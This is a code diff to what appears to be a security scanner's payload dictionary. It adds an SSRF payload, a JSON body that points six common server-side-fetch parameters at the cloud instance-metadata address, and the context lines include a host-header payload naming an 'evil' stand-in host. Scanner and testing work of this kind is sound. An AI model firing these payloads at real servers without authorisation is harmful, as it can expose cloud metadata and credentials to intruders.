@@ -36,6 +36,20 @@ PAYLOADS: dict[str, str] = {
     "host-header/evil": "evil-xfh.example",
     # --- ssrf (metadata target sits in the query value, not a destination) ---
     "ssrf/metadata": "http://169.254.169.254/latest/meta-data/",
+    # Webhook-style SSRF: a JSON body that drives the metadata URL into the
+    # common server-side-fetch param names at once (url/callback/webhook/dest/
+    # uri/target). A server honoring ANY one of them fetches IMDS; the direct-
+    # response body-signature oracle (`ssrf-metadata`) then confirms on the
+    # reflected metadata. Read-only intent (no destructive content), classified
+    # `minimal-write` because it rides a POST.
+    "ssrf/metadata-webhook-body": (
+        '{"url":"http://169.254.169.254/latest/meta-data/",'
+        '"callback":"http://169.254.169.254/latest/meta-data/",'
+        '"webhook":"http://169.254.169.254/latest/meta-data/",'
+        '"dest":"http://169.254.169.254/latest/meta-data/",'
+        '"uri":"http://169.254.169.254/latest/meta-data/",'
+        '"target":"http://169.254.169.254/latest/meta-data/"}'
+    ),
 }
 
 
